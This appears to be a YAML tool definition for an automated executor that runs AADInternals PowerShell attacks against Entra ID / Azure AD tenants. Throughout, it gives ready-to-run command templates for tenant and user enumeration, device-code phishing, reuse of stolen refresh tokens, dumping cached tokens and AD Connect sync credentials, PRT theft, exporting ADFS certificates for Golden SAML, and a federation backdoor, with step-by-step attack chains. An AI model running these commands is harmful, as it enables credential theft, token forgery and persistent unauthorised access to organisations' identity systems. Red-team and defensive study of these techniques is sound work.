@@ -1,0 +1,209 @@
+name: aadinternals
+purpose: AADInternals PowerShell module — Entra ID / Azure AD recon, token abuse, hybrid identity attacks, Golden SAML, PRT theft, sync credential extraction, and federation backdoors.
+binary: pwsh
+platform: windows
+invocations:
+  - description: Import module (run once per session before any cmdlet)
+    template: "Import-Module AADInternals"
+    example: "Import-Module AADInternals"
+
+  - description: List all available AADInternals cmdlets installed on this machine
+    template: "Import-Module AADInternals; Get-Command -Module AADInternals | Select-Object Name | Sort-Object Name"
+    example: "Import-Module AADInternals; Get-Command -Module AADInternals | Select-Object Name | Sort-Object Name"
+
+  # --- Unauthenticated recon (no creds required) ---
+
+  - description: Full unauthenticated recon — tenant ID, domains, federation type, MX, SPF
+    template: "Import-Module AADInternals; Invoke-AADIntReconAsOutsider -DomainName {domain} | Format-Table"
+    example: "Import-Module AADInternals; Invoke-AADIntReconAsOutsider -DomainName target.com | Format-Table"
+
+  - description: Get tenant ID (unauthenticated)
+    template: "Import-Module AADInternals; Get-AADIntTenantID -Domain {domain}"
+    example: "Import-Module AADInternals; Get-AADIntTenantID -Domain target.com"
+
+  - description: Get all registered tenant domains (unauthenticated)
+    template: "Import-Module AADInternals; Get-AADIntTenantDomains -Domain {domain}"
+    example: "Import-Module AADInternals; Get-AADIntTenantDomains -Domain target.com"
+
+  - description: Get federation/login info — shows if ADFS/hybrid is in use (unauthenticated)
+    template: "Import-Module AADInternals; Get-AADIntLoginInformation -Domain {domain}"
+    example: "Import-Module AADInternals; Get-AADIntLoginInformation -Domain target.com"
+
+  - description: "User enumeration as outsider — NOTE: param is -UserEmails (array), not -UserName"
+    template: "Import-Module AADInternals; Invoke-AADIntUserEnumerationAsOutsider -UserEmails {email}"
+    example: "Import-Module AADInternals; Invoke-AADIntUserEnumerationAsOutsider -UserEmails user@target.com,user2@target.com"
+
+  # --- Token acquisition ---
+
+  - description: Get MS Graph token interactively and save to cache
+    template: "Import-Module AADInternals; Get-AADIntAccessTokenForMSGraph -SaveToCache"
+    example: "Import-Module AADInternals; Get-AADIntAccessTokenForMSGraph -SaveToCache"
+
+  - description: Get AAD Graph token interactively and save to cache (needed for user/group/admin cmdlets)
+    template: "Import-Module AADInternals; Get-AADIntAccessTokenForAADGraph -SaveToCache"
+    example: "Import-Module AADInternals; Get-AADIntAccessTokenForAADGraph -SaveToCache"
+
+  - description: Device code phishing — attacker gets code, victim authenticates
+    template: "Import-Module AADInternals; Get-AADIntAccessTokenForMSGraph -DeviceCode -SaveToCache"
+    example: "Import-Module AADInternals; Get-AADIntAccessTokenForMSGraph -DeviceCode -SaveToCache"
+
+  - description: Decode a JWT access token and display its claims
+    template: "Import-Module AADInternals; Read-AADIntAccessToken -AccessToken {token}"
+    example: "Import-Module AADInternals; Read-AADIntAccessToken -AccessToken $at"
+
+  - description: "FOCI refresh token reuse — get new access token for a specific resource using a stolen refresh token. Requires -ClientId (app ID) and -TenantId"
+    template: "Import-Module AADInternals; Get-AADIntAccessTokenWithRefreshToken -ClientId {clientId} -Resource {resource} -TenantId {tenantId} -RefreshToken {rt}"
+    example: "Import-Module AADInternals; Get-AADIntAccessTokenWithRefreshToken -ClientId '1fec8e78-bce4-4aaf-ab1b-5451cc387264' -Resource 'https://graph.microsoft.com' -TenantId $tid -RefreshToken $rt"
+
+  - description: Get MS Graph token using existing refresh token
+    template: "Import-Module AADInternals; Get-AADIntAccessTokenForMSGraph -RefreshToken {rt} -SaveToCache"
+    example: "Import-Module AADInternals; Get-AADIntAccessTokenForMSGraph -RefreshToken $rt -SaveToCache"
+
+  - description: Get Exchange Online token using existing refresh token
+    template: "Import-Module AADInternals; Get-AADIntAccessTokenForEXO -RefreshToken {rt} -SaveToCache"
+    example: "Import-Module AADInternals; Get-AADIntAccessTokenForEXO -RefreshToken $rt -SaveToCache"
+
+  - description: "Get Azure Core Management token (NOTE: cmdlet name has a typo — Managemnt not Management)"
+    template: "Import-Module AADInternals; Get-AADIntAccessTokenForAzureCoreManagemnt -SaveToCache"
+    example: "Import-Module AADInternals; Get-AADIntAccessTokenForAzureCoreManagemnt -SaveToCache"
+
+  - description: Export Azure CLI cached tokens from disk
+    template: "Import-Module AADInternals; Export-AADIntAzureCliTokens"
+    example: "Import-Module AADInternals; Export-AADIntAzureCliTokens"
+
+  - description: Export Teams cached tokens from SQLite
+    template: "Import-Module AADInternals; Export-AADIntTeamsTokens"
+    example: "Import-Module AADInternals; Export-AADIntTeamsTokens"
+
+  # --- Authenticated recon (token required) ---
+
+  - description: Recon as guest — enumerate tenant as invited external user (cache token first)
+    template: "Import-Module AADInternals; Invoke-AADIntReconAsGuest | Format-Table"
+    example: "Import-Module AADInternals; Get-AADIntAccessTokenForAADGraph -SaveToCache; Invoke-AADIntReconAsGuest | Format-Table"
+
+  - description: Full insider recon — users, groups, apps, policies (cache AAD Graph token first)
+    template: "Import-Module AADInternals; Invoke-AADIntReconAsInsider"
+    example: "Import-Module AADInternals; Get-AADIntAccessTokenForAADGraph -SaveToCache; Invoke-AADIntReconAsInsider"
+
+  - description: List all users (requires AAD Graph token in cache)
+    template: "Import-Module AADInternals; Get-AADIntAccessTokenForAADGraph -SaveToCache; Get-AADIntUsers | Select-Object UserPrincipalName,DisplayName,Department"
+    example: "Import-Module AADInternals; Get-AADIntAccessTokenForAADGraph -SaveToCache; Get-AADIntUsers | Select-Object UserPrincipalName,DisplayName,Department"
+
+  - description: List Global Administrators (requires AAD Graph token in cache)
+    template: "Import-Module AADInternals; Get-AADIntAccessTokenForAADGraph -SaveToCache; Get-AADIntGlobalAdmins"
+    example: "Import-Module AADInternals; Get-AADIntAccessTokenForAADGraph -SaveToCache; Get-AADIntGlobalAdmins"
+
+  - description: List Conditional Access policies (requires MS Graph token in cache)
+    template: "Import-Module AADInternals; Get-AADIntAccessTokenForMSGraph -SaveToCache; Get-AADIntConditionalAccessPolicies"
+    example: "Import-Module AADInternals; Get-AADIntAccessTokenForMSGraph -SaveToCache; Get-AADIntConditionalAccessPolicies"
+
+  - description: List service principals / app registrations (requires AAD Graph token in cache)
+    template: "Import-Module AADInternals; Get-AADIntAccessTokenForAADGraph -SaveToCache; Get-AADIntServicePrincipals"
+    example: "Import-Module AADInternals; Get-AADIntAccessTokenForAADGraph -SaveToCache; Get-AADIntServicePrincipals"
+
+  # --- Hybrid identity attacks ---
+
+  - description: Extract Azure AD Connect sync credentials (run on AADConnect server as admin)
+    template: "Import-Module AADInternals; Get-AADIntSyncCredentials"
+    example: "Import-Module AADInternals; Get-AADIntSyncCredentials"
+
+  - description: Extract user NT hash via directory replication (DCSync equivalent for Azure AD)
+    template: "Import-Module AADInternals; Get-AADIntAccessTokenForAADGraph -SaveToCache; Get-AADIntUserNTHash -ObjectId {objectId}"
+    example: "Import-Module AADInternals; Get-AADIntAccessTokenForAADGraph -SaveToCache; Get-AADIntUserNTHash -ObjectId 'xxxxxxxx-xxxx-xxxx-xxxx-xxxxxxxxxxxx'"
+
+  # --- PRT / device attacks ---
+
+  - description: Extract PRT (Primary Refresh Token) from current Windows device
+    template: "Import-Module AADInternals; Get-AADIntUserPRTToken"
+    example: "Import-Module AADInternals; Get-AADIntUserPRTToken"
+
+  - description: "Create a new PRT token from an access token (NOTE: params are -AccessToken, not -RefreshToken/-SessionKey)"
+    template: "Import-Module AADInternals; New-AADIntUserPRTToken -AccessToken {token}"
+    example: "Import-Module AADInternals; New-AADIntUserPRTToken -AccessToken $at"
+
+  - description: Export local device certificate (for device impersonation)
+    template: "Import-Module AADInternals; Export-AADIntLocalDeviceCertificate"
+    example: "Import-Module AADInternals; Export-AADIntLocalDeviceCertificate"
+
+  - description: Export local device transport key
+    template: "Import-Module AADInternals; Export-AADIntLocalDeviceTransportKey"
+    example: "Import-Module AADInternals; Export-AADIntLocalDeviceTransportKey"
+
+  - description: Export PTA agent certificates (for Pass-Through Authentication bypass)
+    template: "Import-Module AADInternals; Export-AADIntProxyAgentCertificates"
+    example: "Import-Module AADInternals; Export-AADIntProxyAgentCertificates"
+
+  # --- Federation / Golden SAML attacks ---
+
+  - description: Export ADFS token signing certificates (Golden SAML prerequisite)
+    template: "Import-Module AADInternals; Export-AADIntADFSCertificates"
+    example: "Import-Module AADInternals; Export-AADIntADFSCertificates"
+
+  - description: Backdoor federation — convert domain to federated with attacker-controlled IDP
+    template: "Import-Module AADInternals; Get-AADIntAccessTokenForAADGraph -SaveToCache; ConvertTo-AADIntBackdoor -DomainName {domain}"
+    example: "Import-Module AADInternals; Get-AADIntAccessTokenForAADGraph -SaveToCache; ConvertTo-AADIntBackdoor -DomainName target.com"
+
+output_parsing: |
+  All cmdlets return PowerShell objects. Useful patterns:
+    Import-Module AADInternals; Get-AADIntAccessTokenForAADGraph -SaveToCache; Get-AADIntUsers | Select UserPrincipalName,DisplayName,Department | Export-Csv users.csv
+    Import-Module AADInternals; Invoke-AADIntReconAsOutsider -DomainName target.com | Format-List
+    Import-Module AADInternals; Read-AADIntAccessToken -AccessToken $at | Select aud,roles,scp,upn,tid
+
+  TOKEN TYPE REQUIRED PER CMDLET:
+    AAD Graph token (Get-AADIntAccessTokenForAADGraph -SaveToCache):
+      Get-AADIntUsers, Get-AADIntGlobalAdmins, Get-AADIntServicePrincipals,
+      Get-AADIntUser, Invoke-AADIntReconAsInsider, Invoke-AADIntReconAsGuest
+    MS Graph token (Get-AADIntAccessTokenForMSGraph -SaveToCache):
+      Get-AADIntConditionalAccessPolicies, Get-AADIntAzureADFeatures
+    No token needed (unauthenticated):
+      Get-AADIntTenantID, Get-AADIntTenantDomains, Get-AADIntLoginInformation,
+      Invoke-AADIntReconAsOutsider, Invoke-AADIntUserEnumerationAsOutsider
+
+  If unsure whether a cmdlet exists:
+    Import-Module AADInternals; Get-Command -Module AADInternals | Where-Object Name -like "*keyword*"
+
+attack_technique_ids:
+  - T1087.004   # Account Discovery: Cloud Account
+  - T1526       # Cloud Service Discovery
+  - T1528       # Steal Application Access Token
+  - T1539       # Steal Web Session Cookie (ESTSAUTH)
+  - T1110.003   # Brute Force: Password Spraying
+  - T1199       # Trusted Relationship (PTA/sync agent abuse)
+  - T1550.001   # Use Alternate Auth: Application Access Token (FOCI refresh token)
+  - T1606.002   # Forge Web Credentials: SAML Tokens (Golden SAML)
+  - T1078.004   # Valid Accounts: Cloud Accounts (PRT abuse)
+  - T1556.007   # Modify Auth Process: Hybrid Identity (federation backdoor)
+
+notes: |
+  Install: Install-Module AADInternals -Force (PowerShell 5.1+ or pwsh)
+  GitHub: https://github.com/Gerenios/AADInternals
+  Docs: https://aadinternals.com/aadinternals/
+
+  IMPORTANT — EVERY cmdlet must be run with Import-Module AADInternals; prefix since
+  the executor launches a fresh pwsh session each time (module not persistent).
+
+  KNOWN TYPO IN MODULE: The Azure Core Management token cmdlet is spelled
+  Get-AADIntAccessTokenForAzureCoreManagemnt (missing 'e' in Management).
+  This is a bug in the module itself — use the typo'd spelling or it will fail.
+
+  TOKEN CACHE: Use -SaveToCache on token cmdlets so subsequent cmdlets don't need
+  -AccessToken passed explicitly. AAD Graph and MS Graph are different tokens —
+  check the output_parsing section for which cmdlet needs which token type.
+
+  USER ENUMERATION: The parameter is -UserEmails (accepts array), NOT -UserName.
+  Example: Invoke-AADIntUserEnumerationAsOutsider -UserEmails user@target.com,admin@target.com
+
+  PRT TOKEN CREATION: New-AADIntUserPRTToken takes -AccessToken, NOT -RefreshToken or -SessionKey.
+
+  FOCI REFRESH TOKEN REUSE: Get-AADIntAccessTokenWithRefreshToken requires ALL of:
+  -ClientId, -Resource, -TenantId, -RefreshToken
+  OR use per-service cmdlets: Get-AADIntAccessTokenForMSGraph -RefreshToken $rt
+
+  KEY ATTACK CHAINS:
+    1. PRT Theft: Get-AADIntUserPRTToken → use PRT for SSO to any O365 resource
+    2. Sync Abuse: Get-AADIntSyncCredentials → reset any non-admin password via AADConnect
+    3. Golden SAML: Export-AADIntADFSCertificates → forge SAML tokens → federated app access
+    4. Federation Backdoor: ConvertTo-AADIntBackdoor → persistent access survives password resets
+    5. FOCI Token Reuse: Get-AADIntAccessTokenWithRefreshToken → new token for any MS resource
+
+  User enumeration and spraying WILL appear in Entra ID sign-in logs.
